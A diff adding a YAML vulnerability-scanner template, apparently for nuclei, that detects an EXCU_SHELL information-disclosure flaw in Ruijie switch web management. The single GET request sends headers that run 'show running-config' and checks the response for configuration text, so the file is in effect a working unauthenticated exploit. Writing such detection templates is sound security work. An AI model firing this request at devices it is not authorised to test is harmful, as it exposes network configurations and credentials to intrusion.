@@ -1,0 +1,28 @@
+id: ruijie-excu-shell-disclosure
+info:
+    name: 锐捷交换机 WEB 管理系统 EXCU_SHELL 信息泄露
+    author: xlens
+    severity: high
+    tags: xlens-seed,ruijie-excu-shell-disclosure,ruijie,disclosure
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/EXCU_SHELL'
+      headers:
+        Cmdnum: "1"
+        Command1: show running-config
+        Confirm1: "n"
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+        - type: word
+          part: body
+          words:
+            - Building configuration
+        - type: word
+          part: body
+          words:
+            - Current configuration
